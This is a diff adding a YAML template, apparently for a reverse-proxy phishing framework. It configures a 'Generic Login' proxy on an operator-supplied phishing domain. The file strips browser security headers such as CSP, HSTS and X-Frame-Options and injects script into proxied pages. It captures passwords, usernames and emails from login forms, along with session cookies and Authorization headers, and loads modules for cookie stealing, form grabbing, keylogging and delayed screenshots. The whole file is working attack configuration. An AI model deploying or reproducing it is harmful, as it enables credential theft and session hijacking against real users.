@@ -1,0 +1,50 @@
+name: Generic Login
+type: proxy
+
+target:
+  domains: []
+
+proxy:
+  phishing_domain: "{operator_domain}"
+  ssl: auto
+  strip_headers:
+    - content-security-policy
+    - content-security-policy-report-only
+    - x-frame-options
+    - strict-transport-security
+    - x-xss-protection
+    - cross-origin-opener-policy
+    - permissions-policy
+  inject_point: before_body_close
+
+capture:
+  credentials:
+    - selector: "input[type='password']"
+      label: password
+    - selector: "input[type='email']"
+      label: email
+    - selector: "input[name='username']"
+      label: username
+    - selector: "input[name='user']"
+      label: username
+    - selector: "input[name='login']"
+      label: username
+    - selector: "input[name='email']"
+      label: email
+  tokens:
+    - cookie: "session*"
+    - cookie: "JSESSIONID"
+    - cookie: "PHPSESSID"
+    - cookie: "auth*"
+    - cookie: "token*"
+    - header: "Authorization"
+
+hook:
+  auto_modules:
+    - recon/fingerprint
+    - creds/cookie_steal
+    - creds/form_grabber
+    - creds/keylogger
+  delayed_modules:
+    - delay: 60
+      module: spy/screenshot
